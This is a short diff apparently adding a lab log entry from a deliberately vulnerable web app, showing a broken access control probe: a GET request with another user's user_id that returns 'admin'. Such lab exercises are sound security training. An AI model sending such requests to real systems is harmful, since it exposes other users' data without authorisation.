@@ -1,0 +1,5 @@
+# Broken access control: request another user_id on the bac module
+# level=low  2026-12-20 03:54:29 +0500
+$ GET /vulnerabilities/bac/?user_id=2&action=view
+
+admin
